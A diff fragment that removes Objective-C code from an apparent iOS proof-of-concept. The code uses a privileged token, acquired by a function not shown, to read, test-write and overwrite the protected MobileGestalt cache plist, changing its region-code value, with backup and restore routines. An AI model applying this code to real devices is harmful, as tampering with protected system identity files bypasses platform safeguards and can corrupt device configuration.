-        if (n == 0) return NO;
-        offset += (size_t)n;
-    }
-    return YES;
-}
-
-static NSString *MGBackupPath(void) {
-    NSString *documents = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-    return [documents stringByAppendingPathComponent:@"MGPoC-original.plist"];
-}
-
-static NSDictionary *MGFinish(NSMutableArray<NSString *> *lines, NSMutableDictionary<NSString *, id> *info, BOOL ok) {
-    info[@"lines"] = [lines copy];
-    info[@"ok"] = @(ok);
-    return [info copy];
-}
-
-NSDictionary *hd_cache_read_info(void) {
-    NSMutableArray<NSString *> *lines = [NSMutableArray array];
-    NSMutableDictionary<NSString *, id> *info = [NSMutableDictionary dictionary];
-    int64_t handle = MAAcquireToken(lines, info);
-    if (handle < 0) return MGFinish(lines, info, NO);
-    NSData *data = [NSData dataWithContentsOfFile:kMGPlist];
-    info[@"plistBytes"] = @(data.length ?: 0);
-    MLog(lines, @"read MobileGestalt plist bytes=%lu", (unsigned long)data.length);
-    if (data.length) {
-        NSError *error = nil;
-        id plist = [NSPropertyListSerialization propertyListWithData:data options:NSPropertyListImmutable format:NULL error:&error];
-        if ([plist isKindOfClass:NSDictionary.class]) {
-            NSDictionary *root = plist;
-            NSDictionary *extra = [root[@"CacheExtra"] isKindOfClass:NSDictionary.class] ? root[@"CacheExtra"] : @{};
-            info[@"cacheUUID"] = root[@"CacheUUID"] ?: @"";
-            info[@"cacheExtraCount"] = @(extra.count);
-            info[@"regionCode"] = extra[kMGRemoteKey] ?: @"";
-            info[@"productType"] = extra[@"h9jDsbgj7xIVeIQ8S3/X3Q"] ?: @"";
-            MLog(lines, @"CacheUUID=%@ CacheExtra=%lu region=%@ product=%@",
-                 info[@"cacheUUID"], (unsigned long)extra.count, info[@"regionCode"], info[@"productType"]);
-        } else {
-            MLog(lines, @"plist parse failed: %@", error.localizedDescription ?: @"not a dictionary");
-        }
-    }
-    MGRelease(handle);
-    return MGFinish(lines, info, data.length > 0);
-}
-
-NSDictionary *hd_cache_rw_test(void) {
-    NSMutableArray<NSString *> *lines = [NSMutableArray array];
-    NSMutableDictionary<NSString *, id> *info = [NSMutableDictionary dictionary];
-    int64_t handle = MAAcquireToken(lines, info);
-    if (handle < 0) return MGFinish(lines, info, NO);
-    errno = 0;
-    int fd = open(kMGPlist.fileSystemRepresentation, O_RDWR);
-    info[@"openRW"] = @(fd >= 0 ? 0 : errno);
-    MLog(lines, @"open MobileGestalt plist O_RDWR fd=%d errno=%d", fd, errno);
-    BOOL rwOK = NO;
-    if (fd >= 0) {
-        NSData *original = MGReadAllFD(fd);
-        info[@"origLen"] = @(original.length ?: 0);
-        if (original.length) {
-            BOOL w1 = MGPWriteAll(fd, original.bytes, original.length);
-            if (w1) fsync(fd);
-            NSData *back1 = MGReadAllFD(fd);
-            BOOL same = [back1 isEqualToData:original];
-            NSMutableData *mutated = [original mutableCopy];
-            ((uint8_t *)mutated.mutableBytes)[0] ^= 0x01;
-            BOOL w2 = MGPWriteAll(fd, mutated.bytes, mutated.length);
-            if (w2) fsync(fd);
-            NSData *back2 = MGReadAllFD(fd);
-            BOOL changed = back2.length == original.length && back2.length > 0 &&
-                           memcmp(back2.bytes, original.bytes, original.length) != 0;
-            BOOL w3 = MGPWriteAll(fd, original.bytes, original.length);
-            if (w3) fsync(fd);
-            NSData *back3 = MGReadAllFD(fd);
-            BOOL restored = [back3 isEqualToData:original];
-            info[@"writeSameOK"] = @(w1 && same);
-            info[@"mutateOK"] = @(w2 && changed);
-            info[@"restoreOK"] = @(w3 && restored);
-            rwOK = (w1 && same && w2 && changed && w3 && restored);
-            MLog(lines, @"rw writeSame=%d mutate=%d restore=%d", (w1 && same), (w2 && changed), (w3 && restored));
-        }
-        close(fd);
-    }
-    MGRelease(handle);
-    return MGFinish(lines, info, rwOK);
-}
-
-NSDictionary *hd_cache_write_region(NSString *code) {
-    NSMutableArray<NSString *> *lines = [NSMutableArray array];
-    NSMutableDictionary<NSString *, id> *info = [NSMutableDictionary dictionary];
-    if (![code isKindOfClass:NSString.class] || !code.length) {
-        MLog(lines, @"region code is empty");
-        return MGFinish(lines, info, NO);
-    }
-    int64_t handle = MAAcquireToken(lines, info);
-    if (handle < 0) return MGFinish(lines, info, NO);
-    NSData *original = [NSData dataWithContentsOfFile:kMGPlist];
-    if (!original.length) {
-        MLog(lines, @"cannot read MobileGestalt plist");
-        MGRelease(handle);
-        return MGFinish(lines, info, NO);
-    }
-    NSString *backupPath = MGBackupPath();
-    if (![NSFileManager.defaultManager fileExistsAtPath:backupPath]) {
-        BOOL saved = [original writeToFile:backupPath options:NSDataWritingAtomic error:nil];
-        MLog(lines, @"backup original (%lu bytes) -> %@ ok=%d", (unsigned long)original.length, backupPath, saved);
-    }
-    NSError *error = nil;
-    id plist = [NSPropertyListSerialization propertyListWithData:original options:NSPropertyListMutableContainersAndLeaves format:NULL error:&error];
-    if (![plist isKindOfClass:NSDictionary.class] ||
-        ![((NSDictionary *)plist)[@"CacheExtra"] isKindOfClass:NSDictionary.class]) {
-        MLog(lines, @"MobileGestalt plist has no CacheExtra dictionary: %@", error.localizedDescription ?: @"");
-        MGRelease(handle);
-        return MGFinish(lines, info, NO);
-    }
-    NSMutableDictionary *root = [plist mutableCopy];
-    NSMutableDictionary *extra = [root[@"CacheExtra"] mutableCopy];
-    extra[kMGRemoteKey] = code;
-    root[@"CacheExtra"] = extra;
-    NSData *updated = [NSPropertyListSerialization dataWithPropertyList:root
-                                                                 format:NSPropertyListBinaryFormat_v1_0
-                                                                options:0 error:&error];
-    if (!updated.length) {
-        MLog(lines, @"plist encode failed: %@", error.localizedDescription ?: @"");
-        MGRelease(handle);
-        return MGFinish(lines, info, NO);
-    }
-    errno = 0;
-    int fd = open(kMGPlist.fileSystemRepresentation, O_WRONLY | O_TRUNC);
-    int openError = errno;
-    MLog(lines, @"open MobileGestalt plist O_WRONLY|O_TRUNC fd=%d errno=%d", fd, openError);
-    BOOL wrote = NO;
-    if (fd >= 0) {
-        wrote = MGPWriteAll(fd, updated.bytes, updated.length);
-        if (wrote) fsync(fd);
-        close(fd);
-    }
-    BOOL verified = NO;
-    if (wrote) {
-        NSData *readback = [NSData dataWithContentsOfFile:kMGPlist];
-        id check = readback.length ? [NSPropertyListSerialization propertyListWithData:readback options:NSPropertyListImmutable format:NULL error:nil] : nil;
-        NSString *value = [check isKindOfClass:NSDictionary.class] &&
-                          [((NSDictionary *)check)[@"CacheExtra"] isKindOfClass:NSDictionary.class]
-                              ? ((NSDictionary *)check)[@"CacheExtra"][kMGRemoteKey] : nil;
-        verified = [value isEqualToString:code];
-        MLog(lines, @"write %lu bytes, readback region=%@ verified=%d", (unsigned long)updated.length, value ?: @"-", verified);
-    }
-    if (!verified) {
-        MLog(lines, @"write failed; restoring original bytes");
-        int restoreFD = open(kMGPlist.fileSystemRepresentation, O_WRONLY | O_TRUNC);
-        if (restoreFD >= 0) {
-            MGPWriteAll(restoreFD, original.bytes, original.length);
-            fsync(restoreFD);
-            close(restoreFD);
-        }
-        MGRelease(handle);
-        return MGFinish(lines, info, NO);
-    }
-    info[@"regionCode"] = code;
-    MGRelease(handle);
-    return MGFinish(lines, info, YES);
-}
-
-NSDictionary *hd_cache_restore_backup(void) {
-    NSMutableArray<NSString *> *lines = [NSMutableArray array];
-    NSMutableDictionary<NSString *, id> *info = [NSMutableDictionary dictionary];
-    NSString *backupPath = MGBackupPath();
-    NSData *original = [NSData dataWithContentsOfFile:backupPath];
-    if (!original.length) {
-        MLog(lines, @"no backup at %@", backupPath);
-        return MGFinish(lines, info, NO);
-    }
-    int64_t handle = MAAcquireToken(lines, info);
-    if (handle < 0) return MGFinish(lines, info, NO);
-    errno = 0;
-    int fd = open(kMGPlist.fileSystemRepresentation, O_WRONLY | O_TRUNC);
-    int openError = errno;
-    MLog(lines, @"restore backup (%lu bytes) open fd=%d errno=%d", (unsigned long)original.length, fd, openError);
-    BOOL wrote = NO;
-    if (fd >= 0) {
-        wrote = MGPWriteAll(fd, original.bytes, original.length);
-        if (wrote) fsync(fd);
-        close(fd);
-    }
-    NSData *readback = [NSData dataWithContentsOfFile:kMGPlist];
-    BOOL verified = wrote && [readback isEqualToData:original];
-    MLog(lines, @"restore readback verified=%d", verified);
-    MGRelease(handle);
-    return MGFinish(lines, info, verified);
 }
